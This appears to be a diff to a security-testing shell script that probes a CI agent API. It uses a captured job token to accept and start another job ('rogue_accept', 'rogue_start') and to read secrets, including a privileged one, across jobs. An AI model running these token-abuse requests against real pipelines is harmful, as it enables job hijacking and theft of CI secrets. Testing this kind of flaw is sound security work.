@@ -136,13 +136,16 @@ except Exception: print("0 -")' 2>/dev/null)
     say "T11a captured_job_token prefix=${jtok:0:5} len=${#jtok} envkeys_slug=$envkeys"
     if [ -n "$jtok" ]; then
       for m in accept start; do
-        r=$(curl -s -m 15 -w '\n%{http_code}' -X PUT -H "Authorization: Token $sess" "$API/jobs/$TGT/$m")
+        if [ "$m" = "accept" ]; then at="$sess"; else at="$jtok"; fi
+        r=$(curl -s -m 15 -w '\n%{http_code}' -X PUT -H "Authorization: Token $at" ${shard:+-H "Buildkite-Pipelines-Shard-Id: $shard"} "$API/jobs/$TGT/$m")
         say "T12 rogue_$m code=$(code_of "$r") body=$(body_of "$r")"
       done
-      r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $jtok" "$API/jobs/$TGT/secrets?key=W3CP_SECRET")
+      r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $jtok" ${shard:+-H "Buildkite-Pipelines-Shard-Id: $shard"} "$API/jobs/$TGT/secrets?key=W3CP_SECRET")
       say "T13 captured_job_token read W3CP_SECRET code=$(code_of "$r") body=$(body_of "$r")"
-      r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $jtok" "$API/jobs/$BUILDKITE_JOB_ID/secrets?key=W3CP_SECRET")
+      r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $jtok" ${shard:+-H "Buildkite-Pipelines-Shard-Id: $shard"} "$API/jobs/$BUILDKITE_JOB_ID/secrets?key=W3CP_SECRET")
       say "T13b captured_job_token read low_job W3CP_SECRET code=$(code_of "$r") body=$(body_of "$r")"
+      r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $jtok" ${shard:+-H "Buildkite-Pipelines-Shard-Id: $shard"} "$API/jobs/$TGT/secrets?key=W3CP_PRIV_SECRET")
+      say "T13c captured_job_token read priv_secret code=$(code_of "$r") body=$(body_of "$r")"
     fi
   fi
 fi
